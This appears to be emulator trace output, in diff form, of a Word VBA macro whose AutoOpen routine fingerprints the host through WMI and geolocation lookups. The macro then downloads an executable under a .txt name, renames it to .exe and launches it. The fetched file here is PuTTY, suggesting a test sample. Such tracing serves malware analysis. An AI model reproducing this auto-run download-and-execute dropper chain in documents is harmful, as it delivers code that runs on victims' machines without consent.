+PCODE:NewMacros:FileOrDirExists:445             , Decompiled      , PROC_ERR:
+PCODE:NewMacros:FileOrDirExists:446             , Decompiled      , MsgBox(((("Error: " & Err.Number) & ". ") & Err.Description), <omitted>, "FileOrDirExists")
+PCODE:NewMacros:FileOrDirExists:447             , Decompiled      , Resume PROC_EXIT
+PCODE:NewMacros:FileOrDirExists:448             , Decompiled      , End Sub
+PCODE:NewMacros:pork:451                        , Decompiled      , Sub pork
+PCODE:NewMacros:pork:453                        , Decompiled      , pork = StrReverse(wrapped)
+PCODE:NewMacros:pork:455                        , Decompiled      , End Sub
+PCODE:NewMacros:AutoOpen:7                       , FullEvaluation    , ws[External.COM.Object] -> GetObject("winmgmts:\\\\.\\root\\cimv2")
+PCODE:NewMacros:AutoOpen:12                      , PartialEvaluation , WordBasic.AppGetNames(names)
+PCODE:NewMacros:AutoOpen:49                      , FullEvaluation    , i -> 1
+PCODE:NewMacros:AutoOpen:94                      , FullEvaluation    , objWMIService[External.COM.Object] -> GetObject("winmgmts:\\\\.\\root\\cimv2")
+PCODE:NewMacros:AutoOpen:95                      , HostAction        , objWMIService[External.COM.Object].ExecQuery("Select * from Win32_Processor", <omitted>, 48)
+PCODE:NewMacros:AutoOpen:113                     , FullEvaluation    , objWMIService[External.COM.Object] -> GetObject("winmgmts:\\\\.\\root\\cimv2")
+PCODE:NewMacros:AutoOpen:114                     , HostAction        , objWMIService[External.COM.Object].ExecQuery("Select * from Win32_Bios", <omitted>, 48)
+PCODE:NewMacros:AutoOpen:137                     , FullEvaluation    , objWMIService[External.COM.Object] -> GetObject("winmgmts:\\\\.\\root\\cimv2")
+PCODE:NewMacros:AutoOpen:138                     , HostAction        , objWMIService[External.COM.Object].ExecQuery("Select * from Win32_PnPEntity", <omitted>, 48)
+PCODE:NewMacros:AutoOpen:157                     , FullEvaluation    , objWMIService[External.COM.Object] -> GetObject("winmgmts:\\\\.\\root\\cimv2")
+PCODE:NewMacros:AutoOpen:158                     , HostAction        , objWMIService[External.COM.Object].ExecQuery("Select * from Win32_ComputerSystem", <omitted>, 48)
+PCODE:NewMacros:AutoOpen:176                     , FullEvaluation    , objWMIService[External.COM.Object] -> GetObject("winmgmts:\\\\.\\root\\cimv2")
+PCODE:NewMacros:AutoOpen:177                     , HostAction        , objWMIService[External.COM.Object].ExecQuery("Select * from Win32_ComputerSystem", <omitted>, 48)
+PCODE:NewMacros:AutoOpen:194                     , FullEvaluation    , request -> CreateObject("WinHttp.WinHttpRequest.5.1")
+PCODE:NewMacros:AutoOpen:197                     , PartialEvaluation , request[WinHttp.WinHttpRequest.5.1].Open("GET", "https://www.maxmind.com/geoip/v2.1/city/me", false)
+PCODE:NewMacros:AutoOpen:198                     , PartialEvaluation , request[WinHttp.WinHttpRequest.5.1].setRequestHeader("Referer", "https://www.maxmind.com/en/locate-my-ip-address")
+PCODE:NewMacros:AutoOpen:199                     , PartialEvaluation , request[WinHttp.WinHttpRequest.5.1].setRequestHeader("User-Agent", "Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0)")
+PCODE:NewMacros:AutoOpen:200                     , PartialEvaluation , request[WinHttp.WinHttpRequest.5.1].setRequestHeader("Host", "www.maxmind.com")
+PCODE:NewMacros:AutoOpen:201                     , PartialEvaluation , request[WinHttp.WinHttpRequest.5.1].Send
+PCODE:NewMacros:AutoOpen:219                     , FullEvaluation    , objWMIService[External.COM.Object] -> GetObject("winmgmts:\\\\.\\root\\cimv2")
+PCODE:NewMacros:AutoOpen:220                     , HostAction        , objWMIService[External.COM.Object].ExecQuery("Select * from Win32_NetworkAdapter")
+PCODE:NewMacros:AutoOpen:243                     , StringValue       , Host -> "location.microsoft.com"
+PCODE:NewMacros:AutoOpen:243                     , HostAction        , GetObject("winmgmts:{impersonationLevel=impersonate}").ExecQuery("Select * from Win32_PingStatus Where Address = \'location.microsoft.com\'")
+PCODE:NewMacros:AutoOpen:243                     , HostAction        , GetObject("winmgmts:{impersonationLevel=impersonate}")
+PCODE:NewMacros:AutoOpen:318                     , EnvEmulation      , Environ("tmp") -> "C:\\Users\\Public\\Temp"
+PCODE:NewMacros:AutoOpen:318                     , PartialEvaluation , Dir("C:\\Users\\Public\\Temp\\Main Folder", vbDirectory)
+PCODE:NewMacros:AutoOpen:321                     , EnvEmulation      , Environ("tmp") -> "C:\\Users\\Public\\Temp"
+PCODE:NewMacros:AutoOpen:321                     , HostAction        , MkDir("C:\\Users\\Public\\Temp\\Main Folder")
+PCODE:NewMacros:AutoOpen:322                     , EnvEmulation      , Environ("tmp") -> "C:\\Users\\Public\\Temp"
+PCODE:NewMacros:AutoOpen:322                     , HostAction        , MkDir("C:\\Users\\Public\\Temp\\Main Folder\\x86")
+PCODE:NewMacros:AutoOpen:323                     , EnvEmulation      , Environ("tmp") -> "C:\\Users\\Public\\Temp"
+PCODE:NewMacros:AutoOpen:323                     , HostAction        , MkDir("C:\\Users\\Public\\Temp\\Main Folder\\x64")
+PCODE:NewMacros:AutoOpen:325                     , EnvEmulation      , Environ("tmp") -> "C:\\Users\\Public\\Temp"
+PCODE:NewMacros:AutoOpen:328                     , FullEvaluation    , WinHttpReq3 -> CreateObject("WinHttp.WinHttpRequest.5.1")
+PCODE:NewMacros:AutoOpen:330                     , StringValue       , myURL -> "https://the.earth.li/~sgtatham/putty/latest/w32/putty.exe"
+PCODE:NewMacros:AutoOpen:330                     , PartialEvaluation , WinHttpReq3[WinHttp.WinHttpRequest.5.1].Open("GET", "https://the.earth.li/~sgtatham/putty/latest/w32/putty.exe", false)
+PCODE:NewMacros:AutoOpen:331                     , PartialEvaluation , WinHttpReq3[WinHttp.WinHttpRequest.5.1].setRequestHeader("User-Agent", "Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.0)")
+PCODE:NewMacros:AutoOpen:332                     , PartialEvaluation , WinHttpReq3[WinHttp.WinHttpRequest.5.1].Send
+PCODE:NewMacros:AutoOpen:335                     , FullEvaluation    , oStream -> CreateObject("ADODB.Stream")
+PCODE:NewMacros:AutoOpen:336                     , HostAction        , oStream[ADODB.Stream].Open
+PCODE:NewMacros:AutoOpen:338                     , HostAction        , oStream[ADODB.Stream].Write(WinHttpReq3.ResponseBody)
+PCODE:NewMacros:AutoOpen:339                     , StringValue       , downloadPath -> "C:\\Users\\Public\\Temp\\\\testing.txt"
+PCODE:NewMacros:AutoOpen:339                     , HostAction        , oStream[ADODB.Stream].SaveToFile("C:\\Users\\Public\\Temp\\\\testing.txt", 2)
+PCODE:NewMacros:AutoOpen:340                     , HostAction        , oStream[ADODB.Stream].Close
+PCODE:NewMacros:AutoOpen:347                     , EnvEmulation      , Environ("tmp") -> "C:\\Users\\Public\\Temp"
+PCODE:NewMacros:AutoOpen:349                     , EnvEmulation      , Environ("tmp") -> "C:\\Users\\Public\\Temp"
+PCODE:NewMacros:AutoOpen:349                     , StringValue       , try -> "\\testing.exe"
+PCODE:NewMacros:AutoOpen:349                     , CallEvaluation    , RenameFileOrDir("C:\\Users\\Public\\Temp\\testing.txt", "C:\\Users\\Public\\Temp\\testing.exe")
+PCODE:NewMacros:AutoOpen:352                     , FullEvaluation    , ShellApp -> CreateObject("shell.application")
+PCODE:NewMacros:AutoOpen:353                     , EnvEmulation      , Environ("TMP") -> "C:\\Users\\Public\\Temp"
+PCODE:NewMacros:AutoOpen:353                     , HostAction        , ShellApp[shell.application].Open("C:\\Users\\Public\\Temp\\testing.exe")
+PCODE:NewMacros:RenameFileOrDir:387              , HostAction        , Kill(strTarget)
+PCODE:NewMacros:RenameFileOrDir:390              , HostAction        , MsgBox("Cannot overwrite a directory", vbOKOnly, "Cannot perform operation")
+PCODE:NewMacros:RenameFileOrDir:398              , PartialEvaluation , Left(strSource, InStr(strSource, ":\\"))
+PCODE:NewMacros:RenameFileOrDir:399              , PartialEvaluation , Left(strTarget, InStr(strTarget, ":\\"))
+PCODE:NewMacros:RenameFileOrDir:403              , HostAction        , MsgBox("Cannot rename directories across drives", vbOKOnly, "Cannot perform operation")
+PCODE:NewMacros:RenameFileOrDir:423              , HostAction        , MsgBox(((("Error: " & Err.Number) & ". ") & Err.Description), <omitted>, "RenameFileOrDir")
+PCODE:NewMacros:FileOrDirExists:436              , PartialEvaluation , Dir(strDest, (vbDirectory + vbNormal))
+PCODE:NewMacros:FileOrDirExists:446              , HostAction        , MsgBox(((("Error: " & Err.Number) & ". ") & Err.Description), <omitted>, "FileOrDirExists")
+PCODE:NewMacros:pork:453                         , PartialEvaluation , StrReverse(wrapped)
